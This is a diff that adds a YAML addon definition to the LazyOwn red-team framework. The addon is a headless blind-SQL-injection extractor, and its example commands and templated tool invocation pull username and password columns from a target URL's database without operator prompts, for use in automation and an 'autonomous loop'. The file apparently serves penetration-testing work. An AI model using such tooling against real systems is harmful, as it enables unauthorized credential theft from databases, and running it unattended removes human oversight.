@@ -1,0 +1,44 @@
+name: sqli_headless
+description: |
+  Headless blind-SQL-injection extraction, the non-interactive surface of
+  the `sqli` command. Where `sqli` prompts for the URL, database, table and
+  columns, this addon takes them as parameters so it runs unattended in
+  automation and the autonomous loop.
+
+  Operator flow: either assign the values
+    assign url http://target/page.php?id=1
+    assign db   dbname
+    assign table users
+    assign col  username,password
+  then run `sqli_headless`; or pass them inline as flags:
+    sqli_headless --url http://target/page.php?id=1 --db dbname --table users --col username,password
+
+  Requirements: python3 and modules/lazysqli.py (shipped with LazyOwn).
+author: LazyOwn RedTeam
+version: '1.0'
+enabled: true
+update: false
+os: any
+trigger: []
+params:
+- name: url
+  type: string
+  required: true
+  description: Injectable target URL.
+- name: db
+  type: string
+  required: true
+  description: Name of the database to read from.
+- name: table
+  type: string
+  required: true
+  description: Name of the table to read from.
+- name: col
+  type: string
+  required: true
+  description: Comma-separated column names to extract.
+tool:
+  name: lazysqli
+  execute_command: python3 modules/lazysqli.py --url {url} --db {db} --table {table} --col {col}
+category: 03. Exploitation
+module_type: exploit
